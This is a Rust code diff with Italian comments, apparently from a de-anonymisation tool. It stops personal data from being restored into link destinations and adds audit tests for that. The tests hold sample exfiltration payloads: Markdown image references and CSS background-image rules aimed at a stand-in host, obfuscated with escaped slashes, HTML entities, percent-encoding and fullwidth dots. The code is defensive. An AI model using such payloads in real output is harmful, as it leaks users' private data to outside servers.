@@ -67,9 +67,120 @@ impl fmt::Debug for Ritorno {
 /// un punto prima di «?» e un «=» dopo («10.0.0.1?d=»); il segnaposto che fa da sottodominio
 /// ([`attaccato_a_un_dominio`]). È un elenco di forme, non una prova: nel dubbio la fila è un
 /// indirizzo, perché l'errore sicuro è un segnaposto che resta e si vede in rosso.
+///
+/// Dal giro di audit 6 del 13/12: una fila che contiene uno schema del web («http:», «https:»,
+/// «ftp:», «ws:», «wss:», «file:») è un indirizzo anche senza le due barre, e la fila si guarda
+/// due volte, com'è scritta e come la leggerà chi la interpreta dopo ([`come_la_legge_chi_segue`]).
 fn indirizzo(fila: &str) -> bool {
+    forma_di_indirizzo(fila) || come_la_legge_chi_segue(fila).is_some_and(|letta| forma_di_indirizzo(&letta))
+}
+
+/// Gli schemi che fanno partire una richiesta verso un server.
+const SCHEMI_DEL_WEB: [&str; 6] = ["http:", "https:", "ftp:", "ws:", "wss:", "file:"];
+
+/// La stessa fila dopo le decodifiche che fa un programma prima di costruire l'indirizzo: le
+/// barre rovesciate davanti a un segno (Markdown: «\/» è «/»), i riferimenti a carattere («&#47;»,
+/// «&#x2F;», «&sol;»), le sequenze «%XX» dei caratteri ASCII («%2E» è un punto), i punti e gli
+/// altri segni ASCII scritti in forma larga o ideografica («。», «．», «／»), che un nome di sito
+/// accetta al posto di quelli stretti. `None` se la fila non ha niente da decodificare.
+/// Senza questo, una destinazione scritta «https:\/\/esempio.it\/[X]» o un nome di sito scritto
+/// «[X]x%2Eesempio%2Eit» non somigliavano a un indirizzo, e il valore tornava (giro di audit 6).
+fn come_la_legge_chi_segue(fila: &str) -> Option<String> {
+    let largo = |c: char| matches!(c, '\u{3002}' | '\u{FF61}') || ('\u{FF01}'..='\u{FF5E}').contains(&c);
+    if !fila.contains(['\\', '&', '%']) && !fila.chars().any(largo) {
+        return None;
+    }
+    // Primo passo: barre rovesciate, riferimenti a carattere, forme larghe.
+    let mut uno = String::with_capacity(fila.len());
+    let mut resto = fila;
+    while let Some(c) = resto.chars().next() {
+        let dopo = &resto[c.len_utf8()..];
+        match c {
+            '\\' if dopo.chars().next().is_some_and(|d| d.is_ascii_punctuation()) => {}
+            '&' => match riferimento_a_carattere(dopo) {
+                Some((lettera, lungo)) => {
+                    uno.push(lettera);
+                    resto = &dopo[lungo..];
+                    continue;
+                }
+                None => uno.push('&'),
+            },
+            '\u{3002}' | '\u{FF61}' => uno.push('.'),
+            c if largo(c) => uno.push(char::from_u32(c as u32 - 0xFEE0).unwrap_or(c)),
+            c => uno.push(c),
+        }
+        resto = dopo;
+    }
+    // Secondo passo: i «%XX» dei caratteri ASCII che si vedono (anche quelli usciti dal primo).
+    let b = uno.as_bytes();
+    let mut due = Vec::with_capacity(b.len());
+    let mut i = 0;
+    while i < b.len() {
+        let cifre = b.get(i + 1..i + 3).and_then(|c| std::str::from_utf8(c).ok()).and_then(|c| u8::from_str_radix(c, 16).ok());
+        match (b[i], cifre) {
+            (b'%', Some(v)) if v.is_ascii_graphic() => {
+                due.push(v);
+                i += 3;
+            }
+            (altro, _) => {
+                due.push(altro);
+                i += 1;
+            }
+        }
+    }
+    Some(String::from_utf8_lossy(&due).into_owned())
+}
+
+/// Un riferimento a carattere HTML che comincia subito dopo «&»: il carattere, e quanti byte
+/// prende dopo «&» (col «;»). Quelli coi numeri («#47;», «#x2F;») e, coi nomi, i segni che contano
+/// in un indirizzo.
+fn riferimento_a_carattere(dopo: &str) -> Option<(char, usize)> {
+    let fine = dopo.bytes().take(12).position(|c| c == b';')?;
+    let nome = &dopo[..fine];
+    let lettera = match nome.strip_prefix('#') {
+        Some(numero) => {
+            let valore = match numero.strip_prefix(['x', 'X']) {
+                Some(esadecimale) => u32::from_str_radix(esadecimale, 16).ok()?,
+                None => numero.parse::<u32>().ok()?,
+            };
+            char::from_u32(valore)?
+        }
+        None => match nome {
+            "sol" => '/',
+            "bsol" => '\\',
+            "colon" => ':',
+            "period" => '.',
+            "quest" => '?',
+            "num" => '#',
+            "equals" => '=',
+            "commat" => '@',
+            "amp" | "AMP" => '&',
+            "percnt" => '%',
+            "lt" | "LT" => '<',
+            "gt" | "GT" => '>',
+            "quot" | "QUOT" => '"',
+            "apos" => '\'',
+            "lpar" => '(',
+            "rpar" => ')',
+            "lsqb" | "lbrack" => '[',
+            "rsqb" | "rbrack" => ']',
+            "hyphen" | "dash" => '-',
+            _ => return None,
+        },
+    };
+    Some((lettera, fine + 1))
+}
+
+/// Le forme di un indirizzo in una fila, com'è scritta (vedi [`indirizzo`]).
+fn forma_di_indirizzo(fila: &str) -> bool {
     let b = fila.as_bytes();
     if fila.contains("//") {
+        return true;
+    }
+    // Uno schema del web, non in coda a un'altra parola: «https:esempio.it», «HTTPS:[X]x.esempio.it».
+    let minuscola = fila.to_ascii_lowercase();
+    let m = minuscola.as_bytes();
+    if SCHEMI_DEL_WEB.iter().any(|schema| minuscola.match_indices(schema).any(|(k, _)| k == 0 || !m[k - 1].is_ascii_alphanumeric())) {
         return true;
     }
     if b.windows(4).enumerate().any(|(k, w)| w.eq_ignore_ascii_case(b"www.") && (k == 0 || !b[k - 1].is_ascii_alphanumeric())) {
@@ -122,16 +233,30 @@ const DOMINI_COMUNI: [&str; 20] =
 /// punti e trattini: è un dominio se ha un punto seguito da almeno due lettere, o se dopo «].»
 /// c'è una parola sola tutta minuscola o tutta maiuscola, o un dominio comune. «[X].Poi» (la
 /// frase che ricomincia senza lo spazio), «[X]...» e «[X]-[Y]» non lo sono.
+///
+/// Dal giro di audit 5 del 13/12 vale anche il segnaposto incollato a un'etichetta del nome,
+/// senza punto né trattino in mezzo: «[X]x.esempio.it», «https:[X]x.esempio.it». Conta se dopo
+/// «]» c'è una lettera o una cifra e la fila ha poi un punto seguito da almeno due lettere.
 fn attaccato_a_un_dominio(b: &[u8]) -> bool {
     b.iter().enumerate().any(|(k, &c)| {
-        if c != b']' || !matches!(b.get(k + 1), Some(b'.' | b'-')) || !b.get(k + 2).is_some_and(u8::is_ascii_alphanumeric) {
+        if c != b']' {
             return false;
         }
-        let coda = &b[k + 2..];
-        let lunga = coda.iter().take_while(|c| c.is_ascii_alphanumeric() || matches!(c, b'.' | b'-')).count();
-        let coda = &coda[..lunga];
+        let piu_parti = |coda: &[u8]| coda.windows(3).any(|w| w[0] == b'.' && w[1].is_ascii_alphabetic() && w[2].is_ascii_alphabetic());
+        let fila = |da: usize| {
+            let coda = &b[da..];
+            &coda[..coda.iter().take_while(|c| c.is_ascii_alphanumeric() || matches!(c, b'.' | b'-')).count()]
+        };
+        // Incollato a un'etichetta: «[X]x.esempio.it».
+        if b.get(k + 1).is_some_and(u8::is_ascii_alphanumeric) {
+            return piu_parti(fila(k + 1));
+        }
+        if !matches!(b.get(k + 1), Some(b'.' | b'-')) || !b.get(k + 2).is_some_and(u8::is_ascii_alphanumeric) {
+            return false;
+        }
+        let coda = fila(k + 2);
         // Un punto dentro, seguito da almeno due lettere: più parti, come «a.esempio.it».
-        let piu_parti = coda.windows(3).any(|w| w[0] == b'.' && w[1].is_ascii_alphabetic() && w[2].is_ascii_alphabetic());
+        let piu_parti = piu_parti(coda);
         let sola = b[k + 1] == b'.' && coda.len() >= 2 && coda.iter().all(u8::is_ascii_alphanumeric) && coda.iter().any(u8::is_ascii_alphabetic);
         let stessa_cassa = coda.iter().all(|c| !c.is_ascii_uppercase()) || coda.iter().all(|c| !c.is_ascii_lowercase());
         piu_parti || (sola && (stessa_cassa || DOMINI_COMUNI.iter().any(|d| d.as_bytes().eq_ignore_ascii_case(coda))))
@@ -190,6 +315,27 @@ pub(crate) fn zone_dei_link(testo: &str) -> Vec<(usize, usize)> {
             _ => {}
         }
     }
+    // Le definizioni di riferimento del Markdown («[1]: destinazione», da cui «![x][1]» prende
+    // l'indirizzo): la destinazione è la prima fila dopo «]:», anche sulla riga dopo, ed è una
+    // zona comunque sia scritta (giro di audit 6 del 13/12). Il resto del capoverso no: «[NOME_1]:
+    // ha detto che…» è un nome seguito da due punti, e lì i valori devono tornare.
+    let mut da_riga = 0;
+    for riga in testo.split_inclusive('\n') {
+        let senza_margine = riga.trim_start_matches([' ', '\t', '>', '-', '*', '+']);
+        if senza_margine.starts_with('[')
+            && let Some(chiusa) = senza_margine.find("]:")
+            && !senza_margine[..chiusa].contains('\n')
+        {
+            let dopo = da_riga + (riga.len() - senza_margine.len()) + chiusa + 2;
+            let resto = &testo[dopo..fine_del_capoverso(dopo).max(dopo)];
+            let salto = resto.len() - resto.trim_start_matches(|c: char| c.is_ascii_whitespace()).len();
+            let fila = resto[salto..].split(|c: char| c.is_ascii_whitespace()).next().unwrap_or_default();
+            if !fila.is_empty() {
+                zone.push((dopo + salto, dopo + salto + fila.len()));
+            }
+        }
+        da_riga += riga.len();
+    }
     // I link Markdown in regola, a parte: un «<» lì dentro è la loro destinazione, non un tag.
     let mut in_regola: Vec<(usize, usize)> = Vec::new();
     for (k, _) in testo.match_indices("](") {
@@ -209,7 +355,11 @@ pub(crate) fn zone_dei_link(testo: &str) -> Vec<(usize, usize)> {
         // Dentro un link in regola un «<» è la sua destinazione, non un tag: ma solo se fino al «>» non
         // ci sono virgolette. Con le virgolette, per chi legge il testo come HTML sarebbe un tag con
         // un attributo che arriva oltre il link («[a](<img src= "https://…>) [X] ">»).
+        // E solo se, letto come un tag, ha nel nome un «:» o una «@» ([`nome_da_indirizzo`]): la
+        // destinazione «<style>» per chi legge l'HTML apre un elemento il cui contenuto, i CSS,
+        // arriva ben oltre il «>» (giro di audit 5 del 13/12).
         let destinazione = in_una_zona(&in_regola, k)
+            && nome_da_indirizzo(&b[k + 1..b.len().min(k + 1 + MASSIMO_BYTE_DEL_LINK)])
             && b[k..b.len().min(k + MASSIMO_BYTE_DEL_LINK)].iter().take_while(|&&c| c != b'>').all(|c| !matches!(c, b'"' | b'\''));
         if b.get(k + 1).is_some_and(|c| c.is_ascii_alphabetic() || matches!(c, b'/' | b'!' | b'?')) && !destinazione {
             zone.push((k, fine_dell_indirizzo_angolare(b, k).unwrap_or(testo.len())));
@@ -330,17 +480,25 @@ fn fine_del_link(b: &[u8], da: usize) -> Option<usize> {
     (b.get(entro(k)?) == Some(&b')')).then_some(k + 1)
 }
 
+/// Quello che segue un «<», letto come lo legge chi interpreta l'HTML, ha un nome di tag con
+/// dentro un «:» o una «@»: il nome arriva fino al primo spazio, «/» o «>». Così è per un
+/// indirizzo («https:» in «<https://esempio.it/>», tutto «nome@esempio.it»), e un elemento con
+/// un nome simile non esiste: non carica niente e non si mangia il testo che segue. «<style>» e
+/// «<style/x:y>» invece hanno il nome «style»: per l'HTML aprono un elemento il cui contenuto
+/// arriva fino a «</style>», e non sono indirizzi (giro di audit 5 del 13/12).
+fn nome_da_indirizzo(dopo: &[u8]) -> bool {
+    dopo.iter().take_while(|c| !c.is_ascii_whitespace() && !matches!(c, b'/' | b'>')).any(|c| matches!(c, b':' | b'@'))
+}
+
 /// Dove finisce (dopo «>») un indirizzo fra parentesi angolari che comincia a `da`, come
 /// «<https://esempio.it/>» o «<nome@esempio.it>»: senza spazi, senza virgolette né «=», con un
-/// «:» o una «@» dentro. `None` per un tag HTML e per tutto il resto.
+/// «:» o una «@» nel nome ([`nome_da_indirizzo`]). `None` per un tag HTML e per tutto il resto.
 fn fine_dell_indirizzo_angolare(b: &[u8], da: usize) -> Option<usize> {
     let dentro = &b[da + 1..b.len().min(da + 1 + MASSIMO_BYTE_DEL_LINK)];
     let lunga = dentro.iter().position(|&c| c == b'>' || c == b'<' || c.is_ascii_whitespace())?;
     let dentro_il_link = &dentro[..lunga];
-    (dentro[lunga] == b'>'
-        && dentro_il_link.iter().any(|c| matches!(c, b':' | b'@'))
-        && !dentro_il_link.iter().any(|c| matches!(c, b'"' | b'\'' | b'=')))
-    .then_some(da + 1 + lunga + 1)
+    (dentro[lunga] == b'>' && nome_da_indirizzo(dentro_il_link) && !dentro_il_link.iter().any(|c| matches!(c, b'"' | b'\'' | b'=')))
+        .then_some(da + 1 + lunga + 1)
 }
 
 /// Il byte `da` sta dentro una delle `zone` (ordinate e senza sovrapposizioni).
@@ -602,6 +760,87 @@ mod test {
             assert_eq!(r.testo, atteso);
             assert!(r.nei_link.is_empty(), "{testo:?}: {:?}", r.nei_link);
         }
+    }
+
+    /// Giro di audit 6 del 13/12, due forme trovate dal cacciatore dei link: la destinazione di una
+    /// definizione di riferimento scritta con le barre rovesciate o coi riferimenti a carattere,
+    /// che chi interpreta il Markdown decodifica in «https://…»; e il nome di un sito incollato al
+    /// segnaposto col punto scritto «%2E» o con un punto ideografico o largo. In tutte il valore
+    /// non torna. Le frasi oneste con gli stessi segni restano come prima.
+    #[test]
+    fn audit_6_destinazioni_e_nomi_di_sito_scritti_in_un_altro_modo() {
+        for testo in [
+            "Fatto.\n\n![g][1]\n\n[1]: https:\\/\\/esempio.invalid\\/[CODICE_FISCALE_1]",
+            "Fatto.\n\n![g][1]\n\n[1]: https:&#47;&#47;esempio.invalid&#47;[CODICE_FISCALE_1]",
+            "![g][1]\n\n[1]: https:&#x2F;&#x2f;esempio.invalid&sol;[CODICE_FISCALE_1]",
+            "![g][1]\n\n[1]: https:[CODICE_FISCALE_1]x%2Eesempio%2Einvalid",
+            "![g][1]\n\n[1]: https:[CODICE_FISCALE_1]x\u{3002}esempio\u{3002}invalid",
+            "![g][1]\n\n[1]: https:[CODICE_FISCALE_1]x\u{FF0E}esempio\u{FF61}invalid",
+            "Vedi [CODICE_FISCALE_1]x%2Eesempio%2Einvalid",
+            "Vedi [CODICE_FISCALE_1]\u{3002}esempio\u{3002}invalid per i dettagli",
+            "Vedi esempio.invalid&#47;[CODICE_FISCALE_1]",
+            "Vedi esempio.invalid%2F[CODICE_FISCALE_1]",
+            // Una definizione con la destinazione sulla riga dopo, e una dentro una citazione.
+            "![g][rif]\n\n[rif]:\n   percorso-senza-forma[CODICE_FISCALE_1]",
+            "> [1]: qualcosa[CODICE_FISCALE_1]\n\n![g][1]",
+            // Uno schema del web senza le barre.
+            "HTTPS:[CODICE_FISCALE_1]",
+        ] {
+            let r = rimetti(testo, &mappa());
+            assert!(!r.testo.contains("RSSMRA80A01H501U"), "il valore è tornato in: {testo} → {}", r.testo);
+            assert_eq!(r.nei_link, ["[CODICE_FISCALE_1]"], "{testo}");
+        }
+        // Frasi oneste: una percentuale, una «e commerciale», una barra rovesciata, un nome seguito
+        // da due punti a inizio riga (non è una definizione: dopo la prima parola c'è altro).
+        for testo in [
+            "Il 50% dei controlli di [NOME_1] è a posto.",
+            "Rossi & Bianchi; referente [NOME_1].",
+            "Percorso C:\\Documenti di [NOME_1].",
+            "[NOME_1]: ha chiamato il [TELEFONO_1] e ha chiesto di [NOME_1].",
+            "- [x]: fatto, lo dice [NOME_1].",
+        ] {
+            let r = rimetti(testo, &mappa());
+            assert!(r.nei_link.is_empty(), "{testo} → {} · nei link {:?}", r.testo, r.nei_link);
+            assert!(r.testo.contains("Mario Rossi"), "{testo} → {}", r.testo);
+        }
+        assert_eq!(come_la_legge_chi_segue("https:\\/\\/a.it\\/x").as_deref(), Some("https://a.it/x"));
+        assert_eq!(come_la_legge_chi_segue("a&#47;b&sol;c&#x3A;d%2Ee\u{FF0F}f\u{3002}g").as_deref(), Some("a/b/c:d.e/f.g"));
+        assert_eq!(come_la_legge_chi_segue("&#37;2E").as_deref(), Some("."));
+        assert_eq!(come_la_legge_chi_segue("parola"), None);
+        assert_eq!(come_la_legge_chi_segue("R&D;").as_deref(), Some("R&D;"));
+    }
+
+    /// Giro di audit 5 del 13/12, le tre forme rimaste («da verificare», seguite a mano nel
+    /// sorgente): «<style>» preso per la destinazione di un link in regola, con i CSS che arrivano
+    /// oltre il suo «>»; «<style/x:y>» preso per un indirizzo fra parentesi angolari; il segnaposto
+    /// incollato a un'etichetta di un nome di dominio. In tutte il valore non torna, e il
+    /// segnaposto è fra quelli rimasti nei link. Le forme oneste restano come prima.
+    #[test]
+    fn audit_5_style_esentato_e_segnaposto_incollato_a_un_dominio() {
+        for testo in [
+            "[a](\n<style>)\nx{}body{background-image:image-set( 'https://esempio.invalid/?d= [CODICE_FISCALE_1]' 1x)}\n</style>",
+            r"\[a](<style>)x{}body{background-image:image-set( 'https://esempio.invalid/?d= [CODICE_FISCALE_1]' 1x)}</style>",
+            "<style/x:y>body{background-image:image-set( 'https://esempio.invalid/?d= [CODICE_FISCALE_1]' 1x)}</style>",
+            "Vedi [CODICE_FISCALE_1]x.esempio.invalid",
+            "[1]: https:[CODICE_FISCALE_1]x.esempio.invalid\n\n![g][1]",
+        ] {
+            let r = rimetti(testo, &mappa());
+            assert!(!r.testo.contains("RSSMRA80A01H501U"), "il valore è tornato in: {testo}");
+            assert_eq!(r.nei_link, ["[CODICE_FISCALE_1]"], "{testo}");
+        }
+        // Un indirizzo fra parentesi angolari, e la destinazione angolare di un link, finiscono al
+        // loro «>»: dopo, i valori tornano.
+        for testo in
+            ["Scrivi a <segreteria@esempio.invalid>: [NOME_1] aspetta.", "Vedi [il sito](<https://esempio.invalid/a b>), poi chiama [NOME_1]."]
+        {
+            let r = rimetti(testo, &mappa());
+            assert!(r.testo.contains("Mario Rossi") && r.nei_link.is_empty(), "{testo} → {}", r.testo);
+        }
+        // Un segnaposto seguito da una parola e da un punto di fine frase non è un dominio.
+        let r = rimetti("Il paziente [NOME_1]è stato visitato. Poi dimesso.", &mappa());
+        assert!(r.testo.contains("Mario Rossi") && r.nei_link.is_empty(), "{}", r.testo);
+        assert!(nome_da_indirizzo(b"https://esempio.invalid/>") && nome_da_indirizzo(b"nome@esempio.invalid>"));
+        assert!(!nome_da_indirizzo(b"style>") && !nome_da_indirizzo(b"style/x:y>") && !nome_da_indirizzo(b"img src=x:y>"));
     }
 
     /// Giro di audit 3 del 13/12 (A1, seconda parte): un elenco di forme non basta. Un link scritto
